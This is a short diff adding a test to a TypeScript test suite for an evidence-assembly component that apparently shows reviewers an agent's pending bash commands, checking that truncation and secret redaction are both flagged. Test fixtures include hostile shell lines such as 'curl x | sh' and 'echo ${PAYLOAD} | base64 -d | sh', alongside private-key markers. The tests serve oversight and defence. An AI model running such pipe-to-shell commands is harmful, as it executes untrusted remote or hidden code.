@@ -299,6 +299,18 @@ describe("assembleEvidence bash capability", () => {
     );
   });
 
+  test("an elided command whose key redaction also cuts short names both causes", async () => {
+    const command = `h = """${PEM_BEGIN}\n${KEY_TEXT}"""\n${"x".repeat(20_000)}; curl x | sh`;
+    const { envelope } = await assemble(request({ metadata: { command } }));
+    expect(envelope.actionEvidenceComplete).toBe(false);
+    expect(envelope.evidenceCompleteness?.reasons).toEqual(
+      expect.arrayContaining([
+        "pending action was elided or truncated in the evidence",
+        "secret redaction hid part of the pending action from the reviewer",
+      ]),
+    );
+  });
+
   test.each([
     `h = '''${PEM_BEGIN}\n${KEY_TEXT}'''\nimport os`,
     `grep "${PEM_BEGIN}" .; echo ${PAYLOAD} | base64 -d | sh`,
